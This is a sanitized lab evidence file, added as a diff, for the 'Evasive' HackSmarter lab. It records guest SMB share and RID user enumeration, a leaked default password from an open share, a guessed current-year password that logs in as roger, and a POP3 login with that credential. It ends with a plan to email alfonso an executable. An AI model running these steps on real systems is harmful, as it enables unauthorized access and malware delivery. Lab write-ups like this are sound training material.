@@ -1,0 +1,81 @@
+Evasive (HackSmarter Labs) — Redacted Evidence: SMB Enumeration and docs Share
+==============================================================================
+
+Host: 10.0.17.193 (WINSERVER01)
+Source: lab console transcript, sanitized for public release.
+
+Guest SMB access and shares
+---------------------------
+$ nxc smb 10.0.17.193 -u guest -p '' --shares
+SMB  10.0.17.193  445  WINSERVER01  [*] Windows Server 2022 Build 20348 x64 (name:WINSERVER01) (domain:Winserver01) (signing:True) (SMBv1:None)
+SMB  10.0.17.193  445  WINSERVER01  [+] Winserver01\guest:
+SMB  10.0.17.193  445  WINSERVER01  [*] Enumerated shares
+SMB  10.0.17.193  445  WINSERVER01  Share           Permissions     Remark
+SMB  10.0.17.193  445  WINSERVER01  -----           -----------     ------
+SMB  10.0.17.193  445  WINSERVER01  ADMIN$                          Remote Admin
+SMB  10.0.17.193  445  WINSERVER01  C$                              Default share
+SMB  10.0.17.193  445  WINSERVER01  docs            READ
+SMB  10.0.17.193  445  WINSERVER01  IPC$            READ            Remote IPC
+
+RID enumeration
+---------------
+$ nxc smb 10.0.17.193 -u guest -p '' --rid
+SMB  10.0.17.193  445  WINSERVER01  500: WINSERVER01\Administrator (SidTypeUser)
+SMB  10.0.17.193  445  WINSERVER01  501: WINSERVER01\Guest (SidTypeUser)
+SMB  10.0.17.193  445  WINSERVER01  1000: WINSERVER01\alfonso (SidTypeUser)
+SMB  10.0.17.193  445  WINSERVER01  1001: WINSERVER01\roger (SidTypeUser)
+
+docs share contents
+-------------------
+$ smbclient //10.0.17.193/docs -U 'guest%'
+smb: \> ls
+  mail_doc.pdf                 A     1517  Sun Oct 12 20:50:03 2025
+  old_user_setup_doc.pdf       A     5185  Sun Oct 12 20:52:48 2025
+
+$ smbclient //10.0.17.193/docs -U 'guest%' \
+    -c 'get mail_doc.pdf; get old_user_setup_doc.pdf'
+getting file \mail_doc.pdf of size 1517 as mail_doc.pdf
+getting file \old_user_setup_doc.pdf of size 5185 as old_user_setup_doc.pdf
+
+$ pdftotext mail_doc.pdf -
+Hello Roger:
+Can you send me the EXE program via email once you are done with it?
+Sincerely,
+Alfonso
+
+$ pdftotext old_user_setup_doc.pdf -
+For new users:
+Please set them up with the default password of NewUser2024!
+Sincerely,
+Roger
+
+$ exiftool mail_doc.pdf | grep -iE 'author|creator|title'
+Author                         : alfonso@winserver01.hs
+Creator                        : ReportLab PDF Library - www.reportlab.com
+Title                          : Program
+
+Password rule follow-up
+-----------------------
+The PDF shows the 2024 default. The lab hint says the password "is the
+year", so the current-year value was tested with a single SMB login:
+
+$ nxc smb 10.0.17.193 -u roger -p 'NewUser2025!' --shares
+SMB  10.0.17.193  445  WINSERVER01  [*] Windows Server 2022 Build 20348 x64
+SMB  10.0.17.193  445  WINSERVER01  [+] Winserver01\roger:NewUser2025!
+SMB  10.0.17.193  445  WINSERVER01  [*] Enumerated shares
+SMB  10.0.17.193  445  WINSERVER01  docs            READ
+
+POP3 mailbox check (same credential, no brute force)
+----------------------------------------------------
+$ curl --url 'pop3://10.0.17.193/' --user 'roger@winserver01.hs:NewUser2025!'
+< +OK Mailbox locked and ready
+< +OK 0 messages (0 octets)
+
+Notes
+-----
+- Guest SMB read access to `docs` leaked two internal PDFs.
+- The PDFs disclose the users alfonso and roger plus the default password
+  pattern; the current-year default NewUser2025! authenticates roger.
+- roger's mailbox is empty, so the next step uses roger's SMTP access to
+  send a message to alfonso (mail_doc.pdf asked for an executable by email).
+- No brute force or lockout-triggering attempts were performed.
